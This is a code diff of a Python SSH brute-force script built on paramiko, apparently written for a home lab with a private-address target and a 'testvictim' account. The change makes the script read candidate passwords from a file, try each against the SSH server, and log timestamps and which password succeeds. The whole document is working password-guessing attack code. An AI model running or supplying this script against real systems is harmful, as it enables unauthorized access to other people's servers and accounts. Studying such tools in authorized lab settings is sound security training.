@@ -1,23 +1,31 @@
 import paramiko
 import time
-
-passwords = ["Testing1","Testing2","Testing3","Testing4","Testing5","Testing6","Testing20"]
+import datetime
 
 log = open("brute_log.txt","a")
-for password in passwords:
+log.write("New brute force run")
+
+with open("passwords.txt", "r") as file:
+  lines = file.readlines()
+
+for line in lines:
+  password = line.strip("\n")
 
   client = paramiko.SSHClient()
-  #must include so set_missing_host_key_policy exception is not raised autoaddpolicy accepts any host key
+  #must include so set_missing_host_key_policy exception is not raised
   client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-
   try:
+    timeNow = datetime.datetime.now()
+    log.write(f"\n{timeNow}\n")
     client.connect(
       hostname="192.168.100.4", 
       username="testvictim",
       password=password,
-      #set to false to ensure only passwords are tested and false positives are not raised
+      #set to false to ensure only passwords are tested
       look_for_keys=False,
-      allow_agent=False
+      allow_agent=False,
+      #waits 5 seconds to connect
+      timeout=5
       )
     print("Success, server connected\n")
     log.write(f"\n{password} is the right password\n")
@@ -25,12 +33,12 @@ for password in passwords:
       
   except paramiko.AuthenticationException:
     print("failed, authentication rejected\n")
-    log.write(f"{password} is not the right password\n")
+    log.write(f"\n{password} is not the right password \n")
     time.sleep(1)
   
   except paramiko.SSHException:
-    print("Connection Error")
-    log.write("There was a connection error")
+    print("Connection Error\n")
+    log.write(f"\nThere was a connection error\n")
 
   finally:
     client.close()
